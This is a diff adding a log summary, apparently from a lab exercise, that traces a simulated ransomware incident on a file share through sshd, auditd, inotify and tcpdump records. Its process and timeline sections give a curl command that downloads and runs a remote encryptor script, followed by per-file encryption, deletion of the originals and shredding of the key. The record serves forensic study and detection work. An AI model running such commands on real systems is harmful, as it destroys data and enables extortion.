@@ -1,0 +1,47 @@
+== AUTHENTICATION  (sshd log) ==
+11:46:15.294  failed: invalid user admin from 127.0.0.1
+11:46:15.745  failed: invalid user administrator from 127.0.0.1
+11:46:16.184  failed: user backup from 127.0.0.1, no accepted key
+11:46:16.640  SUCCESS: extit from 127.0.0.1, ED25519 key SHA256:RkXFi2K4FKlXk…
+11:46:16.898  logout: extit
+
+== PROCESS  (auditd execve, login user extit) ==
+11:46:16.694  ses=4 pid=2839   bash -c curl -s -o /tmp/upd.sh http://198.51.100.10:8000/encryptor.sh && bash /t
+11:46:16.694  ses=4 pid=2840   curl -s -o /tmp/upd.sh http://198.51.100.10:8000/encryptor.sh
+11:46:16.706  ses=4 pid=2842   bash /tmp/upd.sh /srv/examplevet/lab7/share
+11:46:16.710  ses=4 pid=2843   realpath /srv/examplevet/lab7/share
+11:46:16.710  ses=4 pid=2844   mktemp -d
+11:46:16.714  ses=4 pid=2845   age-keygen -o /tmp/tmp.Hf3M6cqwiw/attacker.key
+11:46:16.714  ses=4 pid=2849   grep -o age1[0-9a-z]* /tmp/tmp.Hf3M6cqwiw/attacker.key
+11:46:16.718  ses=4 pid=2850   find /srv/examplevet/lab7/share -type f ! -name *.age ! -name READ_ME.txt -print
+11:46:16.718  ses=4 pid=2852   age ×36   e.g. age -r age1a8v64jkdm728rxs60smmdre6fruayufx7eh6vgyctwhax3q4c
+11:46:16.722  ses=4 pid=2857   rm ×37   e.g. rm -f /srv/examplevet/lab7/share/records/C1004.txt
+11:46:16.882  ses=4 pid=3070   shred -u /tmp/tmp.Hf3M6cqwiw/attacker.key
+11:46:16.890  ses=4 pid=3071   rmdir /tmp/tmp.Hf3M6cqwiw
+
+== FILE  (inotify on the share) ==
+225 events: 37 created (36 *.age, 1 READ_ME), 36 deleted, 152 modified
+first *.age   11:46:16.726  /srv/examplevet/lab7/share/records/C1004.txt.age
+last delete   11:46:16.888  /srv/examplevet/lab7/share/invoices/INV-2607.txt
+note created  11:46:16.895  /srv/examplevet/lab7/share/READ_ME.txt
+
+== NETWORK  (tcpdump, host 198.51.100.10) ==
+11:46:16.707  connect 10.20.0.5.40022 → 198.51.100.10.8000
+              request: GET /encryptor.sh HTTP/1.1   response: HTTP/1.0 200 OK   1059 bytes from server
+
+== TIMELINE ==
+11:46:15.294  auth     failed: invalid user admin from 127.0.0.1
+11:46:15.745  auth     failed: invalid user administrator from 127.0.0.1
+11:46:16.184  auth     failed: user backup from 127.0.0.1, no accepted key
+11:46:16.640  auth     SUCCESS: extit from 127.0.0.1, ED25519 key SHA256:RkXFi2K4FKlXk…
+11:46:16.694  process  extit: bash -c curl -s -o /tmp/upd.sh http://198.51.100.10:8000/encryptor.sh &&
+11:46:16.694  process  extit: curl -s -o /tmp/upd.sh http://198.51.100.10:8000/encryptor.sh
+11:46:16.706  process  extit: bash /tmp/upd.sh /srv/examplevet/lab7/share
+11:46:16.707  network  connect 10.20.0.5.40022 → 198.51.100.10.8000
+11:46:16.707  network  GET /encryptor.sh HTTP/1.1 → HTTP/1.0 200 OK
+11:46:16.714  process  extit: age-keygen -o /tmp/tmp.Hf3M6cqwiw/attacker.key
+11:46:16.718  process  extit: age ×36 (first)
+11:46:16.726  file     first encrypted file: records/C1004.txt.age
+11:46:16.888  file     36 originals deleted (last)
+11:46:16.895  file     READ_ME.txt created
+11:46:16.898  auth     logout: extit
